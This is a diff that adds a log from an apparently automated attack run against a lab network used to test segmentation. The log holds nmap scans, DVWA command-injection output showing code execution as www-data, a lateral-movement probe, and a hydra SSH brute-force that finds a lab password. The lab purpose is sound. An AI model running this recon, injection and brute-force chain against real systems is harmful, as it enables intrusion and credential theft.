@@ -1,0 +1,238 @@
+Kill chain run against T=t1 (flat) — started 2026-08-20T14:34:53Z
+
+===================================================================
+  STEP 1/4 — RECON (nmap from attacker, external position)
+===================================================================
+$ nmap -Pn -T4 --top-ports 20 172.20.1.10 172.20.1.11 172.20.1.12 (public zone)
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-08-20 14:34 UTC
+Nmap scan report for t1-edge-proxy.t1-flat-net (172.20.1.10)
+Host is up (0.0000070s latency).
+
+PORT     STATE  SERVICE
+21/tcp   closed ftp
+22/tcp   closed ssh
+23/tcp   closed telnet
+25/tcp   closed smtp
+53/tcp   closed domain
+80/tcp   open   http
+110/tcp  closed pop3
+111/tcp  closed rpcbind
+135/tcp  closed msrpc
+139/tcp  closed netbios-ssn
+143/tcp  closed imap
+443/tcp  closed https
+445/tcp  closed microsoft-ds
+993/tcp  closed imaps
+995/tcp  closed pop3s
+1723/tcp closed pptp
+3306/tcp closed mysql
+3389/tcp closed ms-wbt-server
+5900/tcp closed vnc
+8080/tcp closed http-proxy
+MAC Address: 1A:05:61:77:93:73 (Unknown)
+
+Nmap scan report for t1-dvwa-app.t1-flat-net (172.20.1.11)
+Host is up (0.000011s latency).
+
+PORT     STATE  SERVICE
+21/tcp   closed ftp
+22/tcp   closed ssh
+23/tcp   closed telnet
+25/tcp   closed smtp
+53/tcp   closed domain
+80/tcp   open   http
+110/tcp  closed pop3
+111/tcp  closed rpcbind
+135/tcp  closed msrpc
+139/tcp  closed netbios-ssn
+143/tcp  closed imap
+443/tcp  closed https
+445/tcp  closed microsoft-ds
+993/tcp  closed imaps
+995/tcp  closed pop3s
+1723/tcp closed pptp
+3306/tcp closed mysql
+3389/tcp closed ms-wbt-server
+5900/tcp closed vnc
+8080/tcp closed http-proxy
+MAC Address: CE:59:3D:36:EB:96 (Unknown)
+
+Nmap scan report for t1-dvwa-db.t1-flat-net (172.20.1.12)
+Host is up (0.0000070s latency).
+
+PORT     STATE  SERVICE
+21/tcp   closed ftp
+22/tcp   closed ssh
+23/tcp   closed telnet
+25/tcp   closed smtp
+53/tcp   closed domain
+80/tcp   closed http
+110/tcp  closed pop3
+111/tcp  closed rpcbind
+135/tcp  closed msrpc
+139/tcp  closed netbios-ssn
+143/tcp  closed imap
+443/tcp  closed https
+445/tcp  closed microsoft-ds
+993/tcp  closed imaps
+995/tcp  closed pop3s
+1723/tcp closed pptp
+3306/tcp open   mysql
+3389/tcp closed ms-wbt-server
+5900/tcp closed vnc
+8080/tcp closed http-proxy
+MAC Address: F2:C7:66:C7:5C:3A (Unknown)
+
+Nmap done: 3 IP addresses (3 hosts up) scanned in 0.13 seconds
+
+$ nmap -Pn -T4 --top-ports 20 172.20.2.11 172.20.2.12 172.20.3.10 172.20.4.10 (app/admin/vpn zones — should be far less visible from here)
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-08-20 14:34 UTC
+Nmap scan report for t1-app-api.t1-flat-net (172.20.2.11)
+Host is up (0.0000060s latency).
+
+PORT     STATE  SERVICE
+21/tcp   closed ftp
+22/tcp   closed ssh
+23/tcp   closed telnet
+25/tcp   closed smtp
+53/tcp   closed domain
+80/tcp   closed http
+110/tcp  closed pop3
+111/tcp  closed rpcbind
+135/tcp  closed msrpc
+139/tcp  closed netbios-ssn
+143/tcp  closed imap
+443/tcp  closed https
+445/tcp  closed microsoft-ds
+993/tcp  closed imaps
+995/tcp  closed pop3s
+1723/tcp closed pptp
+3306/tcp closed mysql
+3389/tcp closed ms-wbt-server
+5900/tcp closed vnc
+8080/tcp open   http-proxy
+MAC Address: 62:32:48:C0:45:C1 (Unknown)
+
+Nmap scan report for t1-app-db.t1-flat-net (172.20.2.12)
+Host is up (0.0000070s latency).
+
+PORT     STATE  SERVICE
+21/tcp   closed ftp
+22/tcp   closed ssh
+23/tcp   closed telnet
+25/tcp   closed smtp
+53/tcp   closed domain
+80/tcp   closed http
+110/tcp  closed pop3
+111/tcp  closed rpcbind
+135/tcp  closed msrpc
+139/tcp  closed netbios-ssn
+143/tcp  closed imap
+443/tcp  closed https
+445/tcp  closed microsoft-ds
+993/tcp  closed imaps
+995/tcp  closed pop3s
+1723/tcp closed pptp
+3306/tcp open   mysql
+3389/tcp closed ms-wbt-server
+5900/tcp closed vnc
+8080/tcp closed http-proxy
+MAC Address: BE:D6:D5:6C:E6:FF (Unknown)
+
+Nmap scan report for t1-admin-bastion.t1-flat-net (172.20.3.10)
+Host is up (0.0000060s latency).
+
+PORT     STATE  SERVICE
+21/tcp   closed ftp
+22/tcp   open   ssh
+23/tcp   closed telnet
+25/tcp   closed smtp
+53/tcp   closed domain
+80/tcp   closed http
+110/tcp  closed pop3
+111/tcp  closed rpcbind
+135/tcp  closed msrpc
+139/tcp  closed netbios-ssn
+143/tcp  closed imap
+443/tcp  closed https
+445/tcp  closed microsoft-ds
+993/tcp  closed imaps
+995/tcp  closed pop3s
+1723/tcp closed pptp
+3306/tcp closed mysql
+3389/tcp closed ms-wbt-server
+5900/tcp closed vnc
+8080/tcp closed http-proxy
+MAC Address: AE:CC:4B:41:F9:E7 (Unknown)
+
+Nmap scan report for t1-vpn-client-sim.t1-flat-net (172.20.4.10)
+Host is up (0.000011s latency).
+
+PORT     STATE  SERVICE
+21/tcp   closed ftp
+22/tcp   closed ssh
+23/tcp   closed telnet
+25/tcp   closed smtp
+53/tcp   closed domain
+80/tcp   closed http
+110/tcp  closed pop3
+111/tcp  closed rpcbind
+135/tcp  closed msrpc
+139/tcp  closed netbios-ssn
+143/tcp  closed imap
+443/tcp  closed https
+445/tcp  closed microsoft-ds
+993/tcp  closed imaps
+995/tcp  closed pop3s
+1723/tcp closed pptp
+3306/tcp closed mysql
+3389/tcp closed ms-wbt-server
+5900/tcp closed vnc
+8080/tcp closed http-proxy
+MAC Address: 7E:54:68:0A:1F:9E (Unknown)
+
+Nmap done: 4 IP addresses (4 hosts up) scanned in 0.18 seconds
+
+===================================================================
+  STEP 2-3/4 — WEB EXPLOITATION (real DVWA RCE) + LATERAL MOVEMENT PROBE
+===================================================================
+--- [1/4] login as admin/password (DVWA's own published default creds — this is the app's credential, not the lab's, see docs/target-app-choice.md) ---
+login: http_code=302
+--- [2/4] force security level to 'low' (this lab measures segmentation/hardening, not DVWA's own optional app-layer filters) ---
+set security=low: http_code=302
+--- [3/4] proof-of-exec via vulnerabilities/exec/ command injection ---
+exploit POST: http_code=200
+response body (command output, extracted from the page's <pre> block):
+		<pre>RCE_PROOF_START
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+ec95f08b6bdf
+www-data
+RCE_PROOF_END
+</pre>
+
+--- [4/4] reusing the SAME exploit for a lateral-movement / DB-bypass connectivity probe ---
+lateral-movement POST: http_code=200
+response body (this is the ground truth: what dvwa-app's own OS could actually reach):
+		<pre>LATMOVE_DBBYPASS_START
+APPDB_3306_REACHABLE
+LATMOVE_BASTION_START
+BASTION_22_REACHABLE
+LATMOVE_END
+</pre>
+
+===================================================================
+  STEP 4/4 — ADMIN BRUTE-FORCE (attacker -> admin-bastion:22, external position)
+===================================================================
+$ hydra -L admin_users.txt -P admin_passwords.txt -t 4 ssh://172.20.3.10 (60s bound)
+Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-08-20 14:34:54
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 6 login tries (l:1/p:6), ~2 tries per task
+[DATA] attacking ssh://172.20.3.10:22/
+[22][ssh] host: 172.20.3.10   login: sysadmin   password: LabAdmin_2026!
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-08-20 14:34:57
+hydra exit code: 0
+
+Kill chain run against T=t1 (flat) — finished 2026-08-20T14:34:57Z
+Evidence written to: /home/claude/infra-segmentation-lab/evidence/flat/kill_chain
